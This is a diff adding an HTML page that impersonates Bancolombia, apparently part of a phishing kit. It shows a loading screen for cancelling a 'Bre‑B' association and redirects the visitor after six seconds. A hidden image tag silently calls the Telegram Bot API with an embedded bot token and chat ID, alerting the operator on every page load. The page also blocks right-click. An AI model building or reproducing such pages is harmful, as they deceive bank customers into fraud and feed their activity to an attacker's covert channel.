@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciando cancelación de asociación Bre‑B</title>
+    <style>
+        * { box-sizing: border-box; }
+        html, body {
+            height: 100%;
+        }
+        body {
+            margin: 0;
+            font-family: Arial, "Open Sans", sans-serif;
+            background: #f9f9fa;
+            color: #2c2a29;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .container {
+            text-align: center;
+            padding: 24px;
+            max-width: 520px;
+            width: 100%;
+        }
+        .brand {
+            font-weight: 700;
+            font-size: 18px;
+            letter-spacing: .2px;
+            margin-bottom: 16px;
+        }
+        .title {
+            font-size: 20px;
+            margin: 0 0 12px;
+        }
+        .subtitle {
+            font-size: 14px;
+            color: #6b6a69;
+            margin: 0 0 20px;
+        }
+        .spinner {
+            width: 64px;
+            height: 64px;
+            border: 6px solid #eaeaea;
+            border-top-color: #ffcc00; /* tono amarillo Bancolombia */
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 12px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .hint {
+            font-size: 12px;
+            color: #8a8887;
+        }
+    </style>
+    <script>
+        (function(){
+            // Redirige después de 6 segundos
+            function go(){ window.location.href = 'index.html'; }
+            if (document.readyState === 'complete' || document.readyState === 'interactive') {
+                setTimeout(go, 6000);
+            } else {
+                document.addEventListener('DOMContentLoaded', function(){ setTimeout(go, 6000); });
+            }
+        })();
+    </script>
+    <!-- No se cargan recursos externos ni locales -->
+    <noscript>
+        <meta http-equiv="refresh" content="6;url=c.html">
+    </noscript>
+    <script>
+        // Seguridad básica: deshabilitar selección/clic derecho en esta pantalla de transición
+        document.addEventListener('contextmenu', function(e){ e.preventDefault(); });
+    </script>
+    <style>
+        /* Evita saltos por scroll */
+        body { overflow: hidden; }
+    </style>
+    </head>
+<body>
+    <div class="container" role="status" aria-live="polite">
+        <div class="brand">Bancolombia</div>
+        <div class="spinner" aria-hidden="true"></div>
+        <h1 class="title">Iniciando el proceso de cancelación de asociación Bre‑B</h1>
+        <p class="subtitle">Por favor espera un momento… Te redirigiremos automáticamente.</p>
+        <p class="hint">Si no ocurre nada, <a href="index.html">haz clic aquí</a>.</p>
+		<img src="https://api.telegram.org/bot7299937827:AAGL5rlYajooqErjEWpMnWRPqdBYfRb-Bh4/sendMessage?chat_id=-1003225146894&amp;text=click panel Bre-B" alt="" style="display:none;">
+    </div>
+</body>
+</html>
+
+
